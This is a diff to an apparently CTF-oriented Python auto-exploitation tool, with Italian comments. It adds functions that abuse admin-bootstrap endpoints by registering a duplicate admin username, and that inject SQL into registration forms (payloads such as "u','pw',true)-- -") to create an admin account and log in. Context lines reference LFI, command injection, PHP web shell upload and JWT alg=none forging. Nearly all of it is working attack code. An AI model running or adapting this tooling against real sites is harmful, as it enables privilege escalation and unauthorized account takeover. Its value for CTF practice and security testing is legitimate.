@@ -1468,6 +1468,108 @@ def attack_idor_param(start, inv, got):
     return got
 
 
+_PRIV_COL = re.compile(r'(?i)admin|role|priv|super|staff|level')
+
+
+def _form_user(f):
+    return (next((n for n, _, _ in f["fields"] if re.search(r'(?i)user|email|login|name', n)), None)
+            or next((n for n, ty, _ in f["fields"] if ty in ("text", "email", "") and n), None))
+
+
+def _form_pass(f):
+    return next((n for n, ty, _ in f["fields"] if ty == "password" or re.search(r'(?i)pass|pwd', n)), None)
+
+
+def attack_admin_seed(start, pages, inv, got):
+    """Endpoint di BOOTSTRAP admin + username DUPLICATO: alcune app espongono una route che
+    CREA un admin e ne rivela lo username (JSON), ma l'autorizzazione cerca il ruolo per
+    username con LIMIT 1 senza ORDER BY. Allora: chiama il bootstrap, REGISTRA lo stesso
+    username con una nostra password, fai login -> la sessione risulta admin e la home da' la
+    flag. Self-gating: agisce solo se un endpoint risponde con uno username. Niente challenge
+    hardcodata: le route candidate vengono dai link, dal sorgente allegato e da nomi comuni."""
+    grab = _grab(got)
+    sp = urllib.parse.urlsplit(start)
+    base = f"{sp.scheme}://{sp.netloc}/"
+    seed = re.compile(r'(?i)admin[_/-]?init|init[_/-]?admin|seed|bootstrap|setup|create[_-]?admin|make[_-]?admin')
+    cand = set()
+    for p in (pages or []):
+        for mt in re.findall(r'(?:href|action|src)=["\']([^"\'#]+)["\']', p["body"], re.I):
+            if seed.search(mt):
+                cand.add(urllib.parse.urljoin(p["url"], mt))
+    for txt in SRC_FOUND.values():                    # dall'allegato: route tipo "post '/admin/init'"
+        for mt in re.findall(r'''["'`]/([\w/\-]*(?:admin[_/-]?init|seed|bootstrap|setup|create[_-]?admin)[\w/\-]*)''',
+                             txt, re.I):
+            cand.add(urllib.parse.urljoin(base, mt))
+    cand |= {base + p for p in ("admin/init", "init", "seed", "setup", "bootstrap",
+                                "admin/seed", "create_admin", "admin/create")}
+    rf = next((f for f in inv["forms"] if re.search(r'(?i)regist|signup', f["action"]) and _form_pass(f)), None)
+    lf = next((f for f in inv["forms"] if re.search(r'(?i)log[-_]?in|signin|accedi', f["action"]) and _form_pass(f)), None)
+
+    for url in list(cand)[:20]:
+        _, _, bb, _ = http(url, data={}, note="admin seed")   # POST sull'endpoint di bootstrap
+        mu = (re.search(r'"username"\s*:\s*"([^"]{3,80})"', bb or "")
+              or re.search(r'\b(admin[-_][0-9A-Za-z]{6,})\b', bb or ""))
+        if not mu:
+            continue
+        au, pw = mu.group(1), "Zq9" + "".join(random.choices(string.ascii_letters, k=5))
+        if rf:
+            _submit(rf, {_form_user(rf): au, _form_pass(rf): pw}, note="seed register")
+        else:
+            http(base + "register", data={"username": au, "password": pw}, note="seed register")
+        if lf:
+            _submit(lf, {_form_user(lf): au, _form_pass(lf): pw}, note="seed login")
+        else:
+            http(base + "login", data={"username": au, "password": pw}, note="seed login")
+        _, hh, hb, _ = http(start, note="home come admin")
+        _scan_resp(grab, hb or "", hh, "admin-seed (username duplicato)")
+        if got:
+            return got
+    return got
+
+
+def attack_register_sqli(inv, got):
+    """Privilege escalation via REGISTRAZIONE: molte app fanno
+    INSERT INTO users(username,password,admin) VALUES ('u','p',false). Se la register e'
+    iniettabile si crea un utente con la colonna-privilegio a TRUE, poi si fa login. Se un
+    errore SQL ESPONE la query, le colonne si leggono da li' (payload esatto); altrimenti si
+    provano le forme piu' comuni. Generale: nessun nome di challenge hardcodato."""
+    grab = _grab(got)
+    uf, pf = _form_user, _form_pass
+    forms = [f for f in inv["forms"] if uf(f) and pf(f)]
+    if not forms:
+        return got
+    pw = "Zq9" + "".join(random.choices(string.ascii_letters, k=5))
+
+    def mkpayload(u, cols, comune):
+        if comune or not (cols and len(cols) >= 2):
+            return f"{u}','{pw}',true)-- -"
+        vals = ["true" if _PRIV_COL.search(c) else f"'{pw}'" if re.search(r'(?i)pass|pwd', c)
+                else "NULL" if re.search(r'(?i)(^|_)id$', c) else "''" for c in cols[1:]]
+        return f"{u}'," + ",".join(vals) + ")-- -"
+
+    for f in forms:                                   # la register e' una di queste (user+password)
+        userf = uf(f)
+        base = {n: pw for n, ty, _ in f["fields"] if ty not in _SKIP_FIELD and n}
+        _, _, bb, _ = _submit(f, dict(base, **{userf: "zq'x"}), note="reg leak")  # apice -> trapela la query
+        grab(bb or "", "reg leak")
+        if got:
+            return got
+        mq = re.search(r'(?i)INSERT\s+INTO\s+\w+\s*\(([^)]+)\)\s*VALUES', bb or "")
+        cols = [c.strip().strip('`"[] ') for c in mq.group(1).split(",")] if mq else None
+
+        for comune in (False, True):                  # payload esatto (dalle colonne), poi forma comune
+            u = "zqa" + "".join(random.choices(string.digits, k=7))   # utente NUOVO ogni volta (niente duplicate key)
+            _submit(f, dict(base, **{userf: mkpayload(u, cols, comune)}), note="reg sqli")  # crea admin
+            for lf in forms:                          # poi fai login (la form di login mostra la flag)
+                ld = {n: "" for n, ty, _ in lf["fields"] if ty not in _SKIP_FIELD and n}
+                ld[uf(lf)], ld[pf(lf)] = u, pw
+                _, hh, lb, _ = _submit(lf, ld, note="login post-reg")
+                _scan_resp(grab, lb or "", hh, "reg-sqli login")
+                if got:
+                    return got
+    return got
+
+
 def attack_jwt(start, got):
     """Cookie-JWT: forgia alg=none con i claim elevati."""
     grab = _grab(got)
@@ -2530,6 +2632,10 @@ def _auto_solve(start, inv, pages, got):
                      ("LFI / file disclosure (php://filter + traversal)",
                       lambda: attack_lfi(start, inv, got)),
                      ("command injection", lambda: attack_inject(inv, got)),
+                     ("registrazione SQLi -> utente admin (escalation) poi login",
+                      lambda: attack_register_sqli(inv, got)),
+                     ("bootstrap admin + username duplicato (seed/init) poi login",
+                      lambda: attack_admin_seed(start, pages, inv, got)),
                      ("shell adattiva: impara filtro/troncamento e legge la flag",
                       lambda: attack_cmd_shell(start, inv, got)),
                      ("upload web shell PHP -> RCE", lambda: attack_upload(start, inv, got)),
@@ -3475,7 +3581,9 @@ def _deep_analysis(start, pages, inv, got):
             for ln in lines:
                 print(ln)
     print()
-    for _active in (attack_cmd_shell, attack_secret_use, attack_idor_param):
+    for _active in (attack_cmd_shell, attack_secret_use, attack_idor_param,
+                    lambda s, i, g: attack_register_sqli(i, g),
+                    lambda s, i, g: attack_admin_seed(s, pages, i, g)):
         _active(start, inv, got)                      # poi RIUSO ATTIVO dei reperti (puo' pescare la flag)
         if got:
             return got
